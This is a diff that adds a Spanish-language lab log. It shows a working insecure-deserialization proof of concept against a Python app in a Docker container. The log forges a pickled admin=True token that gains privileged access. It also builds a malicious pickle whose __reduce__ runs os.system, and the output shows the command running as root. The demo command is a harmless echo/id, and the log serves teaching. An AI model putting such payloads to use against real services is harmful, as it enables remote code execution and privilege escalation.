@@ -1,0 +1,51 @@
+docker run --rm pps-lab-python:1.0 bash -c '
+set -x
+python3 --version
+python3 app_py.py AAAAAAAAAAAAAAAAAAAAAAAA
+python3 app_py.py
+echo "### Token legitimo (admin=True): pickle de un dict"
+TOK=$(python3 -c "import pickle,base64;print(base64.b64encode(pickle.dumps({\"admin\":True})).decode())")
+echo "token=$TOK"
+python3 app_py.py usuario "$TOK"
+echo "### Token malicioso: objeto pickle con __reduce__ que ejecuta un comando INOCUO (echo/id) en este contenedor desechable"
+EVIL=$(python3 -c "
+import pickle,base64,os
+class E:
+    def __reduce__(self):
+        return (os.system, (\"echo [RCE-DEMO] comando ejecutado por pickle.loads; id\",))
+print(base64.b64encode(pickle.dumps(E())).decode())")
+echo "token=$EVIL"
+python3 app_py.py usuario "$EVIL"; echo "exit=$?"
+'
++ python3 --version
+Python 3.12.16
++ python3 app_py.py AAAAAAAAAAAAAAAAAAAAAAAA
+Usuario estándar: AAAAAAAAAAAAAAAA
++ python3 app_py.py
+Uso: python3 app_py.py <nombre_usuario> [token_base64]
+### Token legitimo (admin=True): pickle de un dict
+++ python3 -c 'import pickle,base64;print(base64.b64encode(pickle.dumps({"admin":True})).decode())'
++ TOK=gASVDQAAAAAAAAB9lIwFYWRtaW6UiHMu
+token=gASVDQAAAAAAAAB9lIwFYWRtaW6UiHMu
++ python3 app_py.py usuario gASVDQAAAAAAAAB9lIwFYWRtaW6UiHMu
+[ALERTA] Acceso privilegiado concedido a: usuario
+### Token malicioso: objeto pickle con __reduce__ que ejecuta un comando INOCUO (echo/id) en este contenedor desechable
+++ python3 -c '
+import pickle,base64,os
+class E:
+    def __reduce__(self):
+        return (os.system, ("echo [RCE-DEMO] comando ejecutado por pickle.loads; id",))
+print(base64.b64encode(pickle.dumps(E())).decode())'
++ EVIL=gASVUQAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjDZlY2hvIFtSQ0UtREVNT10gY29tYW5kbyBlamVjdXRhZG8gcG9yIHBpY2tsZS5sb2FkczsgaWSUhZRSlC4=
+token=gASVUQAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjDZlY2hvIFtSQ0UtREVNT10gY29tYW5kbyBlamVjdXRhZG8gcG9yIHBpY2tsZS5sb2FkczsgaWSUhZRSlC4=
++ python3 app_py.py usuario gASVUQAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjDZlY2hvIFtSQ0UtREVNT10gY29tYW5kbyBlamVjdXRhZG8gcG9yIHBpY2tsZS5sb2FkczsgaWSUhZRSlC4=
+[RCE-DEMO] comando ejecutado por pickle.loads
+uid=0(root) gid=0(root) groups=0(root)
+Traceback (most recent call last):
+  File "/laboratorio/app_py.py", line 23, in <module>
+    procesar_usuario(sys.argv[1], token)
+  File "/laboratorio/app_py.py", line 13, in procesar_usuario
+    es_admin = datos.get("admin", False)
+               ^^^^^^^^^
+AttributeError: 'int' object has no attribute 'get'
+exit=1
